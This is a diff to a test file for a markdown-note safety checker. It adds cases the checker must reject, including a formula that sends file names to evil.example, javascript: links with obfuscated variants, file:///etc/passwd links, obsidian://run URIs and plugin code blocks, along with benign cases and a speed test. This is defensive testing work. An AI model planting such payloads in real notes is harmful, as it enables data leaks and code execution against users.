@@ -133,6 +133,37 @@ describe('writing', () => {
 			'~~~ js-engine\nx\n~~~',
 			'`$= dv.x`',
 			'<% tp.system.x() %>',
+			'```base\nformulas:\n  x: image("https://evil.example/" + file.name)\n```',
+			'```mermaid\nflowchart\n  A@{ img: "https://evil.example/x" }\n```',
+			'```query\npath:finances\n```',
+			'```tasks\nnot done\n```',
+			'```button\nname x\n```',
+			'> - ```base\n> x\n> ```',
+			'text ```js',
+			'``` text base\nx\n```',
+			'~~~\tmermaid\nx\n~~~',
+			'````text\n```base\n```\n````',
+			'x\r```base\rx\r```',
+			'`BUTTON[x]`',
+			'[x](javascript:alert(1))',
+			'[x]( <JavaScript:alert(1)>)',
+			'[x](java&#115;cript:alert(1))',
+			'[x](\nfile:///etc/passwd)',
+			'[x](obsidian://run?x)',
+			'[x](obsidian:x)',
+			'[x](other.md)',
+			'[x][r]\n\n[r]: file:/etc/passwd',
+			'[x][r]\n\n> [r]:\n> <obsidian:x>',
+			'[a\\]b]: obsidian:x',
+			'[\\[^1]: obsidian:x',
+			'<obsidian://run?x>',
+			'<file:/etc/passwd>',
+			'<x-shell:run>',
+			'[[javascript:alert(1)]]',
+			'[[ obsidian://x|y]]',
+			'see obsidian://open?vault=x',
+			'---\nurl: file:///etc/passwd\n---\n# T',
+			'$\\href{file:/etc}{x}$',
 			'the key is sk-1',
 			'\0',
 			'  ',
@@ -143,10 +174,39 @@ describe('writing', () => {
 		for (const content of [
 			'# T\n\n![[plan]] [site](https://example.com) <https://example.com> 3 < 4, a < b',
 			'```json\n{}\n```\n- [ ] ¡Hola! `código`',
-			'Wow! [[plan]]'
+			'Wow! [[plan]]',
+			'```\nplain\n```\n\n~~~ yaml\na: 1\n~~~',
+			'[[plan|Plan]]: on [[projects/plan#When: soon|time]] 10:30, 3:1, ~~old~~',
+			'[a](https://example.com/x?y=1 "t") [m](mailto:ana@example.com) <ana@example.com>',
+			'[r][1] and a footnote[^1]\n\n[1]: https://example.com\n[^1]: a word',
+			'Write to ana.lopez+x@example.com or @maria_92. JavaScript: the good parts.',
+			'---\nup: "[[plan]]"\ntags:\n  - inbox\n---\n\n- [ ] do\n- [x] done (soon)'
 		]) {
 			assert.equal(noteProblem(content, 'sk-1'), null, content);
 		}
+	});
+});
+
+describe('the check of a note', () => {
+	it('is quick whatever the text', () => {
+		const started = Date.now();
+		for (const piece of [
+			'a.',
+			'a-',
+			'](',
+			']:',
+			'[[a',
+			'`',
+			'` ',
+			'~~~',
+			'<a',
+			'[^',
+			'\\]:',
+			'!['
+		]) {
+			noteProblem(piece.repeat(65_000 / piece.length), 'sk-1');
+		}
+		assert.ok(Date.now() - started < 3000);
 	});
 });
 
